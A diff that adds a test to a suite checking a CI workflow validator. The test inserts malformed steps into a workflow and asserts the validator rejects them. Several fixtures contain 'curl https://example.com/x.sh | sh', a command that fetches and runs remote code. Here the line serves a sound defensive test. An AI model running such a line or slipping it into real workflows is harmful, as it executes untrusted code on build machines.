@@ -803,6 +803,32 @@ describe('the failure-artifact step (owner decision, founder round 32, 2026-11-3
       }
     });
 
+    test('a run or uses not on the dash line, or a second one in a step', () => {
+      const install = '      - run: pnpm e2e:install\n';
+      for (const [extra, phrase] of [
+        [
+          '      - name: fetch\n        run: curl https://example.com/x.sh | sh\n',
+          "a step's first key is run or uses",
+        ],
+        [
+          '      - name: fetch\n        run: curl https://example.com/x.sh | sh\n',
+          "run and uses appear only on a step's dash line",
+        ],
+        ['      - id: other\n        uses: some/action@v1\n', "a step's first key is run or uses"],
+        [
+          '      - id: other\n        uses: some/action@v1\n',
+          "run and uses appear only on a step's dash line",
+        ],
+        [
+          '      - run: pnpm lint\n        run: curl https://example.com/x.sh | sh\n',
+          "run and uses appear only on a step's dash line",
+        ],
+      ]) {
+        const weakened = workflow.replace(install, extra + install);
+        assert.ok(unreadable(weakened, phrase), extra);
+      }
+    });
+
     test('an upload-artifact line anywhere outside the validated step', () => {
       const commented = workflow.replace(step, step + '          # actions/upload-artifact@v4\n');
       assert.ok(names(commented, 'CI_ARTIFACT_STEP_MISPLACED', 'found 2 lines, 1 steps'));
